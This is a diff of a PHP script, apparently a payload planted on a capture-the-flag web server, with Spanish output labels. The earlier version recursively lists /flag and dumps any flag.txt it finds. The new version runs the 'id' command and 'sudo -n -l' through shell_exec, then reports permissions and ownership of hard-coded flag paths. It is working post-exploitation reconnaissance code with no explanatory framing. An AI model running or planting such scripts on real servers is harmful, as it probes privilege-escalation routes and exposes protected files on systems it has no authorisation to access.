@@ -1,45 +1,34 @@
 
 <?php
-header('Content-Type: text/plain; charset=utf-8');
+$paths = [
+    '/flag',
+    '/flag/bbbbbf7beab6cef50e861fdbbe4cc2d4',
+    '/flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt'
+];
 
-$base = '/flag';
+echo "<pre>";
 
-echo "=== ENUMERACION DE /flag ===\n";
+echo "=== IDENTIDAD ===\n";
+echo shell_exec('id 2>&1');
 
-function explorar($path, $nivel = 0) {
-    if ($nivel > 8 || !is_readable($path)) {
-        return;
+echo "\n=== SUDO ===\n";
+echo shell_exec('sudo -n -l 2>&1');
+
+foreach ($paths as $path) {
+    echo "\n=== $path ===\n";
+
+    $s = @stat($path);
+
+    if ($s === false) {
+        echo "No se puede consultar stat\n";
+        continue;
     }
 
-    $items = @scandir($path);
-
-    if ($items === false) {
-        echo "[SIN ACCESO] $path\n";
-        return;
-    }
-
-    foreach ($items as $item) {
-        if ($item === '.' || $item === '..') {
-            continue;
-        }
-
-        $full = $path . '/' . $item;
-
-        if (is_dir($full)) {
-            echo "[DIRECTORIO] $full\n";
-            explorar($full, $nivel + 1);
-        } elseif ($item === 'flag.txt') {
-            echo "[FLAG ENCONTRADA] $full\n";
-
-            if (is_readable($full)) {
-                echo "[CONTENIDO]\n";
-                echo file_get_contents($full) . "\n";
-            } else {
-                echo "[SIN PERMISO DE LECTURA]\n";
-            }
-        }
-    }
+    printf("Permisos: %o\n", $s['mode'] & 07777);
+    echo "UID propietario: " . $s['uid'] . "\n";
+    echo "GID propietario: " . $s['gid'] . "\n";
+    echo "Legible: " . (is_readable($path) ? 'SI' : 'NO') . "\n";
 }
 
-explorar($base);
+echo "</pre>";
 ?>
